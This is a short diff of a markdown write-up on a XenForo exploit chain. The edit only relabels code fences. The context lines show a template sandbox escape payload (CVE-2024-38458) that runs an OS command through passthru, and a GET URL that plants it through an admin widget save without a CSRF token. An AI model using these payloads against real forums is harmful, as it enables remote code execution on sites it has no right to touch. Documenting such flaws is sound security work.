@@ -117,7 +117,7 @@ check) → template sandbox escape → arbitrary PHP callback
 
 ### Vulnerability 1: Template Sandbox Escape (CVE-2024-38458)
 
-```
+```text
 {{ $xf.app.em.getRepository('XF\Util\Arr').filterRecursive(['id'],'passthru') }}
 ```
 
@@ -128,7 +128,7 @@ Executes `passthru('id')` → OS `id` command.
 XenForo only performs CSRF checks on POST — widget save works via GET with no
 token:
 
-```
+```text
 /admin.php?widgets/save&definition_id=html&widget_key=RCE&positions[pub_sidebar_top]=1&display_condition=true&options[template]={{$xf.app.em.getRepository('XF\Util\Arr').filterRecursive(['id'],'passthru')}}
 ```
 
